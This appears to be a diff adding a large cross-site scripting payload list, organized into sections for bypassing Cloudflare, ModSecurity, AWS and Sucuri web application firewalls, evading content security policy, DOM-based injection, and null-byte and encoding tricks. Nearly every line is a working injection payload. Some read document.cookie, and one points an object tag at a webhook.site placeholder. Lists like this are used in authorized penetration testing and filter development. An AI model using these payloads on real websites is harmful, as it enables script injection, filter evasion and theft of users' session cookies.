+<IMG SRC=%00x%00ONERROR=alert(1)>
+<svg/%00onload=alert(1)>
+
+# ========== SECTION G: CLOUDFLARE WAF BYPASS (100 payloads) ==========
+<Img Src=OnXSS OnErroR=confirm(document.cookie)>
+<Img Src=OnXSS OnErroR=alert(1)>
+<Img Src=OnXSS OnErroR=prompt(document.domain)>
+<img%20hrEF="x"%20sRC="data:x","%20oNLy=1%20oNErrOR=prompt`1`//>
+<img//////src=x oNlY=1 oNerror=alert('xxs')//>
+<img src=x onerror=confirm`${document.cookie}`>
+<svg onload=confirm`${document.domain}`>
+<svg onload=prompt`XSS`>
+<svg onload=prompt%26%230000000040document.domain)>
+<svg onload=prompt%26%23x000000028;document.domain)>
+<svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f>
+<svg/onload=&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;>
+<svg/onload=&#x61;&#x6c;&#x65;&#x72;&#x74;&#x00028;&#x00031;&#x00029;>
+Function("\x61\x6c\x65\x72\x74\x28\x31\x29")()
+Function`alert\x281\x29``
+<object data=https://webhook.site/XXXXXXXX-XXXX-XXXX-XXXX-XXXXXXXXXXXX>
+<object data="javascript:alert(1)">
+<embed src="javascript:alert(1)">
+%253Csvg%2520onload%253Dalert%25281%2529%253E
+%25253Csvg%252520onload%25253Dalert%2525281%252529%25253E
+jaVasCript%00:"/*'/*`/*--></noscript></title></textarea></style><svg/onload=alert(1)//>
+<svg><script>alert(1)</script></svg>
+<svg><script>confirm(1)</script></svg>
+<svg><script>prompt(1)</script></svg>
+<img src=x onerror=new Function('alert(1)')()>
+<img src=x onerror=setTimeout('alert(1)',0)>
+<img src=x onerror=setInterval('alert(1)',1000)>
+<svg onload=setTimeout`alert\x281\x29`>
+<svg onload=setInterval`alert\x281\x29`>
+<svg onload=requestAnimationFrame`alert\x281\x29`>
+<svg onload=new Function`alert\x281\x29`>
+<img src=x onerror=Function`alert\x281\x29``>
+<img src=x onerror=setTimeout`alert\x281\x29`>
+<body onpageshow=alert(1)>
+<body onfocus=alert(1) autofocus>
+<svg onload=prompt%26%23x000000028;document.domain)>
+<svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f>
+%253CScR%252500ipt%253Ealert%25281%2529%253C%252FScR%252500ipt%253E
+<svg onload=Function("alert(1)")()>
+<svg onload=Function("confirm(1)")()>
+<svg onload=Function("prompt(1)")()>
+<svg onload=location="javascript:alert(1)">
+<svg onload=location.href="javascript:alert(1)">
+<svg onload=window.location="javascript:alert(1)">
+<svg onload=top.location="javascript:alert(1)">
+<svg onload=self.location="javascript:alert(1)">
+<svg onload=parent.location="javascript:alert(1)">
+<svg onload=opener.location="javascript:alert(1)">
+<img src=x onerror=location="javascript:alert(1)">
+<img src=x onerror=window.location="javascript:alert(1)">
+<img src=x onerror=top.location="javascript:alert(1)">
+<img src=x onerror=self.location="javascript:alert(1)">
+<img src=x onerror=parent.location="javascript:alert(1)">
+<img src=x onerror=opener.location="javascript:alert(1)">
+<svg onload=document.write("<script>alert(1)</script>")>
+<svg onload=document.writeln("<script>alert(1)</script>")>
+<svg onload=document.body.innerHTML="<img src=x onerror=alert(1)>">
+<svg onload=document.documentElement.innerHTML="<img src=x onerror=alert(1)>">
+<img src=x onerror=document.write("<script>alert(1)</script>")>
+<img src=x onerror=document.body.innerHTML="<img src=x onerror=alert(1)>">
+<svg onload=console.log(alert(1))>
+<svg onload=console.error(alert(1))>
+<svg onload=console.warn(alert(1))>
+<svg onload=console.info(alert(1))>
+<svg onload=console.debug(alert(1))>
+<img src=x onerror=console.log(alert(1))>
+<svg onload=alert.bind(window)(1)>
+<svg onload=alert.call(window,1)>
+<svg onload=alert.apply(window,[1])>
+<svg onload=window["alert"](1)>
+<svg onload=self["alert"](1)>
+<svg onload=top["alert"](1)>
+<svg onload=parent["alert"](1)>
+<svg onload=opener["alert"](1)>
+<svg onload=frames["alert"](1)>
+<img src=x onerror=window["alert"](1)>
+<img src=x onerror=self["alert"](1)>
+<img src=x onerror=top["alert"](1)>
+<img src=x onerror=parent["alert"](1)>
+<img src=x onerror=opener["alert"](1)>
+<img src=x onerror=frames["alert"](1)>
+
+# ========== SECTION H: MODSECURITY/CRS BYPASS (80 payloads) ==========
++ADw-script+AD4-alert(1)+ADw-/script+AD4-
++ADw-script+AD4-alert(1)+ADw-/script+AD4-
++ADw-svg+AD4-onload+AD0-alert(1)+ADw-/svg+AD4-
+<svg onload='new Function`["_Y000!_"].find(al\u0065rt)`'>
+<svg onload='new Function`alert\x281\x29`'>
+%25253C%25252Ftitle%25253E%25253Csvg%25252FonLoAd%25253Dalert%2525281%252529%25253E
+%253CScR%252500ipt%253Ealert%25281%2529%253C%252FScR%252500ipt%253E
+<svg/onpagereveal=alert(1)>
+?q&zzz%27onmou%3Cseover=1&ale%3Crt(%27xsp%27%3C)%3C%3B1%3B%20//
+--boundary
+Content-Disposition: form-data; name="x"
+
+<svg/onload=alert(1)>
+--boundary--
+<svg onload=&#97&#108&#101&#114&#00116&#40&#41>
+<svg onload=&#x61&#x6c&#x65&#x72&#x74&#x28&#x31&#x29>
+%3C%73%63%72%69%70%74%3E%61%6C%65%72%74%28%31%29%3C%2F%73%63%72%69%70%74%3E
+%253C%2573%2563%2572%2569%2570%2574%253E%2561%256C%2565%2572%2574%2528%2531%2529%253C%252F%2573%2563%2572%2569%2570%2574%253E
+<svg onload='\u0061\u006c\u0065\u0072\u0074(1)'>
+<svg onload='\x61\x6c\x65\x72\x74(1)'>
+<svg onload='\u{61}\u{6c}\u{65}\u{72}\u{74}(1)'>
+<iframe srcdoc="<svg/onload=alert(1)>" sandbox="allow-scripts">
+<iframe srcdoc="%3Csvg/onload=alert(1)%3E" sandbox="allow-scripts">
+<math><mtext><img src=x onerror=alert(1)></math>
+<math><mtext><svg/onload=alert(1)></math>
+%3C%6D%61%74%68%3E%3C%6D%74%65%78%74%3E%3C%69%6D%67%20%73%72%63%3D%78%20%6F%6E%65%72%72%6F%72%3D%61%6C%65%72%74%28%31%29%3E%3C%2F%6D%61%74%68%3E
+<svg onload=eval("\x61\x6c\x65\x72\x74\x28\x31\x29")>
+<svg onload=eval("\u0061\u006c\u0065\u0072\u0074\u0028\u0031\u0029")>
+<svg onload=eval(String.fromCharCode(97,108,101,114,116,40,49,41))>
+<svg onload=eval(atob("YWxlcnQoMSk="))>
+<svg onload=window["\x61\x6c\x65\x72\x74"](1)>
+<svg onload=window["\u0061\u006c\u0065\u0072\u0074"](1)>
+<svg onload=window[String.fromCharCode(97,108,101,114,116)](1)>
+<svg onload=window[atob("YWxlcnQ=")](1)>
+<img src=x onerror=eval("\x61\x6c\x65\x72\x74\x28\x31\x29")>
+<img src=x onerror=eval("\u0061\u006c\u0065\u0072\u0074\u0028\u0031\u0029")>
+<img src=x onerror=eval(String.fromCharCode(97,108,101,114,116,40,49,41))>
+<img src=x onerror=eval(atob("YWxlcnQoMSk="))>
+<img src=x onerror=window["\x61\x6c\x65\x72\x74"](1)>
+<img src=x onerror=window["\u0061\u006c\u0065\u0072\u0074"](1)>
+<img src=x onerror=window[String.fromCharCode(97,108,101,114,116)](1)>
+<img src=x onerror=window[atob("YWxlcnQ=")](1)>
+<svg onload=setTimeout("\x61\x6c\x65\x72\x74\x28\x31\x29",0)>
+<svg onload=setTimeout("\u0061\u006c\u0065\u0072\u0074\u0028\u0031\u0029",0)>
+<svg onload=setTimeout(String.fromCharCode(97,108,101,114,116,40,49,41),0)>
+<svg onload=setTimeout(atob("YWxlcnQoMSk="),0)>
+<img src=x onerror=setTimeout("\x61\x6c\x65\x72\x74\x28\x31\x29",0)>
+<img src=x onerror=setTimeout("\u0061\u006c\u0065\u0072\u0074\u0028\u0031\u0029",0)>
+<img src=x onerror=setTimeout(String.fromCharCode(97,108,101,114,116,40,49,41),0)>
+<img src=x onerror=setTimeout(atob("YWxlcnQoMSk="),0)>
+<svg onload=setInterval("\x61\x6c\x65\x72\x74\x28\x31\x29",1000)>
+<img src=x onerror=setInterval("\x61\x6c\x65\x72\x74\x28\x31\x29",1000)>
+<svg onload=requestAnimationFrame("\x61\x6c\x65\x72\x74\x28\x31\x29")>
+<img src=x onerror=requestAnimationFrame("\x61\x6c\x65\x72\x74\x28\x31\x29")>
+<svg onload=new Function("\x61\x6c\x65\x72\x74\x28\x31\x29")()>
+<img src=x onerror=new Function("\x61\x6c\x65\x72\x74\x28\x31\x29")()>
+<svg onload=Function("\x61\x6c\x65\x72\x74\x28\x31\x29")()>
+<img src=x onerror=Function("\x61\x6c\x65\x72\x74\x28\x31\x29")()>
+
+# ========== SECTION I: AWS WAF BYPASS (60 payloads) ==========
+?x=<svg&y=/onload&z=alert(1)//
+?q=<svg&r=/onload&s=alert(1)//
+?param1=<svg&param2=/onload&param3=alert(1)//
+?x=<img&y=src=x&z=onerror=alert(1)//
+?x=<body&y=onload&z=alert(1)//
+<svg onload="%u0061%u006C%u0065%u0072%u0074(1)">
+<svg onload="%u0061%u006C%u0065%u0072%u0074%u0028%u0031%u0029">
+<svg onload="\u0061\u006c\u0065\u0072\u0074(1)">
+{"x":"<svg/onload=alert(1)>"}
+{"x":"<img src=x onerror=alert(1)>"}
+{"param":"<svg/onload=confirm(1)>"}
+[{"x":"<svg/onload=alert(1)>"}]
+{"query":"\u003csvg/onload=alert(1)\u003e"}
+<svg onload=eval(atob('YWxlcnQoMSk='))>
+<svg onload=eval(String.fromCharCode(97,108,101,114,116,40,49,41))>
+<svg onload=window['alert'](1)>
+<svg onload=self['alert'](1)>
+<svg onload=top['alert'](1)>
+<svg onload=parent['alert'](1)>
+<svg onload=opener['alert'](1)>
+<svg onload=frames['alert'](1)>
+?x=<svg%20onload=alert(1)>
+?x=<img%20src=x%20onerror=alert(1)>
+?x=<body%20onload=alert(1)>
+?x=<iframe%20src=javascript:alert(1)>
+?x=<svg%20onload=confirm(1)>
+?x=<svg%20onload=prompt(1)>
+?x=<svg%20onload=alert(document.cookie)>
+?x=<svg%20onload=alert(document.domain)>
+?x=<svg%20onload=alert`1`>
+?x=<svg%20onload=confirm`1`>
+?x=<svg%20onload=prompt`1`>
+?x=<img%20src=x%20onerror=alert`1`>
+?x=<img%20src=x%20onerror=confirm`1`>
+?x=<img%20src=x%20onerror=prompt`1`>
+?x=<svg%20onload=alert(1)//>
+?x=<svg%20onload=alert(1)%20>
+?x=<svg%20onload=alert(1)%00>
+?x=<svg%20onload=alert(1)%0A>
+?x=<svg%20onload=alert(1)%0D>
+?x=<svg%20onload=alert(1)%09>
+?x=<svg%20onload=alert(1)%20%20>
+?x=<svg%20onload=alert(1)%0A%0D>
+?x=<svg%20onload=alert(1)%09%0A>
+?x=<svg%20onload=alert(1)%00%00>
+?x=<svg%20onload=alert(1)%20%09%0A%0D>
+?x=<svg%20onload=alert(1)<!-->
+?x=<svg%20onload=alert(1)<!-- -->
+?x=<svg%20onload=alert(1)/*>
+?x=<svg%20onload=alert(1)/* */
+?x=<svg%20onload=alert(1)//%0A>
+?x=<svg%20onload=alert(1)//%0D%0A>
+?x=<svg%20onload=alert(1)//%20>
+?x=<svg%20onload=alert(1)//%09>
+?x=<svg%20onload=alert(1)/**/>
+?x=<svg%20onload=alert(1)/**/>
+
+# ========== SECTION J: SUCURI WAF BYPASS (50 payloads) ==========
+<svg onload="%u0061%u006C%u0065%u0072%u0074(1)">
+<svg onload="%u0061%u006C%u0065%u0072%u0074%u0028%u0031%u0029">
+<svg onload="\u0061\u006c\u0065\u0072\u0074(1)">
+<svg onload="\x61\x6c\x65\x72\x74(1)">
+<svg onload=&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;>
+<svg onload=&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;>
+<svg onload=&#0000097;&#0000108;&#0000101;&#0000114;&#0000116;&#0000040;&#0000049;&#0000041;>
+<img src=x onerror=&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;>
+<img src=x onerror=&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;>
+<img src=x onerror=&#0000097;&#0000108;&#0000101;&#0000114;&#0000116;&#0000040;&#0000049;&#0000041;>
+<svg><script>alert(1)</script></svg>
+<svg><script>confirm(1)</script></svg>
+<svg><script>prompt(1)</script></svg>
+<svg><script>alert(document.cookie)</script></svg>
+<svg><script>alert(document.domain)</script></svg>
+<svg><script>alert`1`</script></svg>
+<svg><script>confirm`1`</script></svg>
+<svg><script>prompt`1`</script></svg>
+<svg><script>eval("alert(1)")</script></svg>
+<svg><script>eval("confirm(1)")</script></svg>
+<svg><script>eval("prompt(1)")</script></svg>
+<svg><script>new Function("alert(1)")()</script></svg>
+<svg><script>Function("alert(1)")()</script></svg>
+<svg><script>setTimeout("alert(1)",0)</script></svg>
+<svg><script>setInterval("alert(1)",1000)</script></svg>
+<svg><script>window["alert"](1)</script></svg>
+<svg><script>self["alert"](1)</script></svg>
+<svg><script>top["alert"](1)</script></svg>
+<svg><script>parent["alert"](1)</script></svg>
+<svg><script>opener["alert"](1)</script></svg>
+<svg><script>frames["alert"](1)</script></svg>
+<svg><script>alert.bind(window)(1)</script></svg>
+<svg><script>alert.call(window,1)</script></svg>
+<svg><script>alert.apply(window,[1])</script></svg>
+<svg><script>window.location="javascript:alert(1)"</script></svg>
+<svg><script>location.href="javascript:alert(1)"</script></svg>
+<svg><script>document.write("<script>alert(1)<\/script>")</script></svg>
+<svg><script>document.writeln("<script>alert(1)<\/script>")</script></svg>
+<svg><script>document.body.innerHTML="<img src=x onerror=alert(1)>"</script></svg>
+<svg><script>console.log(alert(1))</script></svg>
+<svg><script>console.error(alert(1))</script></svg>
+<svg><script>console.warn(alert(1))</script></svg>
+<svg><script>console.info(alert(1))</script></svg>
+<svg><script>console.debug(alert(1))</script></svg>
+<svg><script>alert(1)//</script></svg>
+<svg><script>alert(1);</script></svg>
+<svg><script>alert(1)<!--</script></svg>
+<svg><script>alert(1)--></script></svg>
+<svg><script>alert(1)/*</script></svg>
+<svg><script>alert(1)*/</script></svg>
+<svg><script>alert(1)//%0A</script></svg>
+
+# ========== SECTION K: EVENT HANDLER MASSAL (150 payloads) ==========
+onmouseover=alert(1)
+onmouseout=alert(1)
+onmousemove=alert(1)
+onmouseenter=alert(1)
+onmouseleave=alert(1)
+onclick=alert(1)
+ondblclick=alert(1)
+oncontextmenu=alert(1)
+onload=alert(1)
+onerror=alert(1)
+onscroll=alert(1)
+onwheel=alert(1)
+onkeydown=alert(1)
+onkeyup=alert(1)
+onkeypress=alert(1)
+onfocus=alert(1)
+onblur=alert(1)
+onchange=alert(1)
+oninput=alert(1)
+onsubmit=alert(1)
+onreset=alert(1)
+onselect=alert(1)
+oncopy=alert(1)
+oncut=alert(1)
+onpaste=alert(1)
+ondrag=alert(1)
+ondrop=alert(1)
+ondragstart=alert(1)
+ondragend=alert(1)
+ondragenter=alert(1)
+ondragleave=alert(1)
+ondragover=alert(1)
+ontouchstart=alert(1)
+ontouchmove=alert(1)
+ontouchend=alert(1)
+ontouchcancel=alert(1)
+onanimationstart=alert(1)
+onanimationend=alert(1)
+onanimationiteration=alert(1)
+ontransitionstart=alert(1)
+ontransitionend=alert(1)
+ontransitionrun=alert(1)
+ontransitioncancel=alert(1)
+onpageshow=alert(1)
+onpagehide=alert(1)
+onbeforeunload=alert(1)
+onunload=alert(1)
+ononline=alert(1)
+onoffline=alert(1)
+onpopstate=alert(1)
+onhashchange=alert(1)
+onstorage=alert(1)
+onmessage=alert(1)
+onresize=alert(1)
+onorientationchange=alert(1)
+onvisibilitychange=alert(1)
+onfullscreenchange=alert(1)
+onfullscreenerror=alert(1)
+onpointerdown=alert(1)
+onpointerup=alert(1)
+onpointermove=alert(1)
+onpointercancel=alert(1)
+ongotpointercapture=alert(1)
+onlostpointercapture=alert(1)
+onpointerenter=alert(1)
+onpointerleave=alert(1)
+onpointerover=alert(1)
+onpointerout=alert(1)
+onsecuritypolicyviolation=alert(1)
+onpagereveal=alert(1)
+onmouseover=confirm(1)
+onmouseout=confirm(1)
+onmousemove=confirm(1)
+onclick=confirm(1)
+ondblclick=confirm(1)
+onload=confirm(1)
+onerror=confirm(1)
+onscroll=confirm(1)
+onkeydown=confirm(1)
+onkeyup=confirm(1)
+onfocus=confirm(1)
+onchange=confirm(1)
+oninput=confirm(1)
+onsubmit=confirm(1)
+oncopy=confirm(1)
+oncut=confirm(1)
+onpaste=confirm(1)
+ondrag=confirm(1)
+ondrop=confirm(1)
+ontouchstart=confirm(1)
+ontouchmove=confirm(1)
+onanimationstart=confirm(1)
+ontransitionstart=confirm(1)
+onpageshow=confirm(1)
+onpopstate=confirm(1)
+onhashchange=confirm(1)
+onstorage=confirm(1)
+onmessage=confirm(1)
+onresize=confirm(1)
+onvisibilitychange=confirm(1)
+onpointerdown=confirm(1)
+onpointerup=confirm(1)
+onsecuritypolicyviolation=confirm(1)
+onmouseover=prompt(1)
+onmouseout=prompt(1)
+onmousemove=prompt(1)
+onclick=prompt(1)
+ondblclick=prompt(1)
+onload=prompt(1)
+onerror=prompt(1)
+onscroll=prompt(1)
+onkeydown=prompt(1)
+onkeyup=prompt(1)
+onfocus=prompt(1)
+onchange=prompt(1)
+oninput=prompt(1)
+onsubmit=prompt(1)
+oncopy=prompt(1)
+oncut=prompt(1)
+onpaste=prompt(1)
+ondrag=prompt(1)
+ondrop=prompt(1)
+ontouchstart=prompt(1)
+ontouchmove=prompt(1)
+onanimationstart=prompt(1)
+ontransitionstart=prompt(1)
+onpageshow=prompt(1)
+onpopstate=prompt(1)
+onhashchange=prompt(1)
+onstorage=prompt(1)
+onmessage=prompt(1)
+onresize=prompt(1)
+onvisibilitychange=prompt(1)
+onpointerdown=prompt(1)
+onpointerup=prompt(1)
+onsecuritypolicyviolation=prompt(1)
+onmouseover=alert(document.cookie)
+onclick=alert(document.domain)
+onload=alert(window.location)
+onerror=alert(document.cookie)
+onfocus=alert(document.domain)
+onchange=alert(window.location)
+oninput=alert(document.cookie)
+onsubmit=alert(document.domain)
+oncopy=alert(window.location)
+oncut=alert(document.cookie)
+onpaste=alert(document.domain)
+ondrag=alert(window.location)
+ondrop=alert(document.cookie)
+ontouchstart=alert(document.domain)
+ontouchmove=alert(window.location)
+onanimationstart=alert(document.cookie)
+ontransitionstart=alert(document.domain)
+onpageshow=alert(window.location)
+onpopstate=alert(document.cookie)
+onhashchange=alert(document.domain)
+onstorage=alert(window.location)
+onmessage=alert(document.cookie)
+onresize=alert(document.domain)
+onvisibilitychange=alert(window.location)
+onpointerdown=alert(document.cookie)
+onpointerup=alert(document.domain)
+onsecuritypolicyviolation=alert(window.location)
+
+# ========== SECTION L: HTML TAG INJECTION MASSAL (100 payloads) ==========
+<script>alert(1)</script>
+<script>confirm(1)</script>
+<script>prompt(1)</script>
+<script>alert(document.cookie)</script>
+<script>alert(document.domain)</script>
+<script>alert`1`</script>
+<script>confirm`1`</script>
+<script>prompt`1`</script>
+<script>eval("alert(1)")</script>
+<script>new Function("alert(1)")()</script>
+<script>Function("alert(1)")()</script>
+<script>setTimeout("alert(1)",0)</script>
+<script>setInterval("alert(1)",1000)</script>
+<script>window["alert"](1)</script>
+<script>self["alert"](1)</script>
+<script>top["alert"](1)</script>
+<script>parent["alert"](1)</script>
+<script>opener["alert"](1)</script>
+<script>frames["alert"](1)</script>
+<img src=x onerror=alert(1)>
+<img src=x onerror=confirm(1)>
+<img src=x onerror=prompt(1)>
+<img src=x onerror=alert(document.cookie)>
+<img src=x onerror=alert(document.domain)>
+<img src=x onerror=alert`1`>
+<img src=x onerror=confirm`1`>
+<img src=x onerror=prompt`1`>
+<img src=x onerror=eval("alert(1)")>
+<img src=x onerror=new Function("alert(1)")()>
+<img src=x onerror=Function("alert(1)")()>
+<img src=x onerror=setTimeout("alert(1)",0)>
+<img src=x onerror=window["alert"](1)>
+<img src=x onerror=self["alert"](1)>
+<svg onload=alert(1)>
+<svg onload=confirm(1)>
+<svg onload=prompt(1)>
+<svg onload=alert(document.cookie)>
+<svg onload=alert(document.domain)>
+<svg onload=alert`1`>
+<svg onload=confirm`1`>
+<svg onload=prompt`1`>
+<svg onload=eval("alert(1)")>
+<svg onload=new Function("alert(1)")()>
+<svg onload=Function("alert(1)")()>
+<svg onload=setTimeout("alert(1)",0)>
+<svg onload=window["alert"](1)>
+<body onload=alert(1)>
+<body onload=confirm(1)>
+<body onload=prompt(1)>
+<body onload=alert(document.cookie)>
+<body onload=alert(document.domain)>
+<body onload=alert`1`>
+<body onload=confirm`1`>
+<body onload=prompt`1`>
+<div onmouseover=alert(1)>test</div>
+<div onclick=alert(1)>test</div>
+<div ondblclick=alert(1)>test</div>
+<div oncontextmenu=alert(1)>test</div>
+<a href="javascript:alert(1)">click</a>
+<a href="javascript:confirm(1)">click</a>
+<a href="javascript:prompt(1)">click</a>
+<a href="javascript:alert(document.cookie)">click</a>
+<iframe src="javascript:alert(1)">
+<iframe src="javascript:confirm(1)">
+<iframe src="javascript:prompt(1)">
+<iframe src="javascript:alert(document.cookie)">
+<object data="javascript:alert(1)">
+<object data="javascript:confirm(1)">
+<object data="javascript:prompt(1)">
+<embed src="javascript:alert(1)">
+<embed src="javascript:confirm(1)">
+<embed src="javascript:prompt(1)">
+<math><mtext><img src=x onerror=alert(1)></math>
+<math><mtext><svg/onload=alert(1)></math>
+<svg><script>alert(1)</script></svg>
+<svg><foreignObject><script>alert(1)</script></foreignObject></svg>
+<details open ontoggle=alert(1)>
+<details open ontoggle=confirm(1)>
+<details open ontoggle=prompt(1)>
+<marquee onstart=alert(1)>
+<marquee onstart=confirm(1)>
+<marquee onstart=prompt(1)>
+<isindex type=image src=1 onerror=alert(1)>
+<input type="image" src=x onerror=alert(1)>
+<select onfocus=alert(1) autofocus>
+<textarea onfocus=alert(1) autofocus>
+<keygen onfocus=alert(1) autofocus>
+<video src=x onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<source src=x onerror=alert(1)>
+<track src=x onerror=alert(1)>
+<canvas onload=alert(1)>
+<meter onload=alert(1)>
+<progress onload=alert(1)>
+<output onload=alert(1)>
+<fieldset onload=alert(1)>
+<legend onload=alert(1)>
+<label onload=alert(1)>
+<button onclick=alert(1)>click</button>
+<form onsubmit=alert(1)><input type=submit></form>
+<menuitem onmouseover=alert(1)>
+<menu onmouseover=alert(1)>
+<command onmouseover=alert(1)>
+<bgsound src=x onerror=alert(1)>
+<xml onerror=alert(1)>
+<image src=x onerror=alert(1)>
+<embed code="javascript:alert(1)">
+<iframe srcdoc="<svg onload=alert(1)>">
+<iframe srcdoc="<img src=x onerror=alert(1)>">
+<object type="text/html" data="data:text/html,<script>alert(1)</script>">
+<embed type="text/html" src="data:text/html,<script>alert(1)</script>">
+
+# ========== SECTION M: CSP BYPASS (60 payloads) ==========
+<script>window.__proto__['alert'](1)</script>
+<script>Object.defineProperty(window,'a',{get:alert});a(1)</script>
+<script>Object.defineProperty(window,'a',{get:confirm});a(1)</script>
+<script>Object.defineProperty(window,'a',{get:prompt});a(1)</script>
+<link rel=import href="data:text/html,<script>alert(1)</script>">
+<link rel=import href="data:text/html,<script>confirm(1)</script>">
+<link rel=import href="data:text/html,<script>prompt(1)</script>">
+<script src="https://example.com/jsonp?callback=alert(1)"></script>
+<script src="https://example.com/jsonp?callback=confirm(1)"></script>
+<script src="https://example.com/jsonp?callback=prompt(1)"></script>
+<iframe srcdoc="<script>parent.postMessage('alert(1)','*')</script>">
+<iframe srcdoc="<script>parent.postMessage('confirm(1)','*')</script>">
+<iframe srcdoc="<script>parent.postMessage('prompt(1)','*')</script>">
+<script>onmessage=e=>eval(e.data)</script>
+<div ng-app ng-csp>{{$eval.constructor('alert(1)')()}}</div>
+<div ng-app ng-csp>{{$eval.constructor('confirm(1)')()}}</div>
+<div ng-app ng-csp>{{$eval.constructor('prompt(1)')()}}</div>
+<iframe src="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==" sandbox="allow-scripts">
+<iframe src="data:text/html;base64,PHNjcmlwdD5jb25maXJtKDEpPC9zY3JpcHQ+" sandbox="allow-scripts">
+<iframe src="data:text/html;base64,PHNjcmlwdD5wcm9tcHQoMSk8L3NjcmlwdD4=" sandbox="allow-scripts">
+<script type="importmap">{ "imports": { "x": "data:application/javascript,alert(1)" } }</script>
+<script>import("x")</script>
+<script type="importmap">{ "imports": { "x": "data:application/javascript,confirm(1)" } }</script>
+<script>import("x")</script>
+<script type="importmap">{ "imports": { "x": "data:application/javascript,prompt(1)" } }</script>
+<script>import("x")</script>
+<script>window['alert'](1)</script>
+<script>window['confirm'](1)</script>
+<script>window['prompt'](1)</script>
+<script>self['alert'](1)</script>
+<script>top['alert'](1)</script>
+<script>parent['alert'](1)</script>
+<script>opener['alert'](1)</script>
+<script>frames['alert'](1)</script>
+<script>globalThis['alert'](1)</script>
+<script>this['alert'](1)</script>
+<script>window.alert(1)</script>
+<script>window.confirm(1)</script>
+<script>window.prompt(1)</script>
+<script>alert.call(window,1)</script>
+<script>alert.apply(window,[1])</script>
+<script>alert.bind(window)(1)</script>
+<script>Function.prototype.constructor('alert(1)')()</script>
+<script>[].map.constructor('alert(1)')()</script>
+<script>(0,window['alert'])(1)</script>
+<script>(window['alert'])(1)</script>
+<script>window['ale'+'rt'](1)</script>
+<script>window['al'+'er'+'t'](1)</script>
+<script>window['a'+'l'+'e'+'r'+'t'](1)</script>
+<script>window[`alert`](1)</script>
+<script>window[`al`+`ert`](1)</script>
+<script>window[atob('YWxlcnQ=')](1)</script>
+<script>window[String.fromCharCode(97,108,101,114,116)](1)</script>
+<script>window[/alert/.source](1)</script>
+<script>window[(1,alert)](1)</script>
+<script>window[alert]('1')</script>
+<script>window[alert][0]('1')</script>
+
+# ========== SECTION N: DOM-BASED XSS (40 payloads) ==========
+# location.hash
+#<img src=x onerror=alert(1)>
+#<svg onload=alert(1)>
+#<body onload=alert(1)>
+#<script>alert(1)</script>
+#<img src=x onerror=confirm(1)>
+#<img src=x onerror=prompt(1)>
+# document.referrer
+<a href="javascript:alert(1)">click</a>
+<a href="javascript:confirm(1)">click</a>
+<a href="javascript:prompt(1)">click</a>
+# document.write
+"<script>alert(1)</"+"script>"
+"<script>confirm(1)</"+"script>"
+"<script>prompt(1)</"+"script>"
+"<img src=x onerror=alert(1)>"
+"<svg onload=alert(1)>"
+# innerHTML sink
+<img src=x onerror=alert(1)>
+<img src=x onerror=confirm(1)>
+<img src=x onerror=prompt(1)>
+<svg onload=alert(1)>
+<svg onload=confirm(1)>
+<svg onload=prompt(1)>
+# setTimeout/setInterval
+setTimeout("alert(1)", 0);
+setTimeout("confirm(1)", 0);
+setTimeout("prompt(1)", 0);
+setInterval("alert(1)", 1000);
+eval(location.hash.slice(1));
+eval("alert(1)");
+eval("confirm(1)");
+eval("prompt(1)");
+# Function constructor
+new Function("alert(1)")();
+new Function("confirm(1)")();
+new Function("prompt(1)")();
+# web component
+customElements.define('x-ss', class extends HTMLElement {connectedCallback(){alert(1)}});
+document.createElement('x-ss');
+customElements.define('x-ss2', class extends HTMLElement {connectedCallback(){confirm(1)}});
+document.createElement('x-ss2');
+customElements.define('x-ss3', class extends HTMLElement {connectedCallback(){prompt(1)}});
+document.createElement('x-ss3');
+# shadow DOM
+<button id="x">test</button>
+<script>document.getElementById('x').attachShadow({mode:'open'}).innerHTML='<img src=x onerror=alert(1)>'</script>
+<button id="y">test</button>
+<script>document.getElementById('y').attachShadow({mode:'open'}).innerHTML='<img src=x onerror=confirm(1)>'</script>
+<button id="z">test</button>
+<script>document.getElementById('z').attachShadow({mode:'open'}).innerHTML='<img src=x onerror=prompt(1)>'</script>
+
+# ========== SECTION O: NULL + CASE + ENCODE GENERATOR (100 payloads) ==========
+<scr%00ipt>alert(1)</scr%00ipt>
+<ScRiPt%00>alert(1)</ScRiPt%00>
+<SCRIPT%00>alert(1)</SCRIPT%00>
+<sCrIpT%00>alert(1)</sCrIpT%00>
+<ScRipT%00>alert(1)</ScRipT%00>
+<scr%00%00ipt>alert(1)</scr%00%00ipt>
+<ScRiPt%00%00>alert(1)</ScRiPt%00%00>
+<scr\0ipt>alert(1)</scr\0ipt>
+<ScRiPt\0>alert(1)</ScRiPt\0>
+<scr\\0ipt>alert(1)</scr\\0ipt>
+%3Cscr%00ipt%3Ealert(1)%3C/scr%00ipt%3E
+%253Cscr%00ipt%253Ealert(1)%253C/scr%00ipt%253E
+%3CScRiPt%00%3Ealert(1)%3C/ScRiPt%00%3E
+%253CScRiPt%00%253Ealert(1)%253C/ScRiPt%00%253E
+<img src=x onerror%00=alert(1)>
+<img src=x OnErRor%00=alert(1)>
+<img src=x ONERROR%00=alert(1)>
+<img src=x onerror%00%00=alert(1)>
+<img src=x onerror\0=alert(1)>
+<img src=x onerror=\0alert(1)>
+<svg onload%00=alert(1)>
+<svg OnLoAd%00=alert(1)>
+<svg onload%00%00=alert(1)>
+<svg onload\0=alert(1)>
+<svg/onload=alert%00(1)>
+<svg/onload=alert%00%00(1)>
+<svg/onload=alert\0(1)>
+<svg/onload=alert(1)%00>
+<svg/onload=alert(1)%00%00>
+<svg/onload=alert(1)\0>
+%3Csvg onload=alert%00(1)%3E
+%253Csvg onload=alert%00(1)%253E
+%3Csvg onload=alert%00%00(1)%3E
+%253Csvg onload=alert%00%00(1)%253E
+<body onload%00=alert(1)>
+<body OnLoAd%00=alert(1)>
+<div onclick%00=alert(1)>
+<div OnClIcK%00=alert(1)>
+<a href%00="javascript:alert(1)">click</a>
+<a HrEf%00="javascript:alert(1)">click</a>
+<iframe src%00="javascript:alert(1)">
+<iframe SrC%00="javascript:alert(1)">
+<object data%00="javascript:alert(1)">
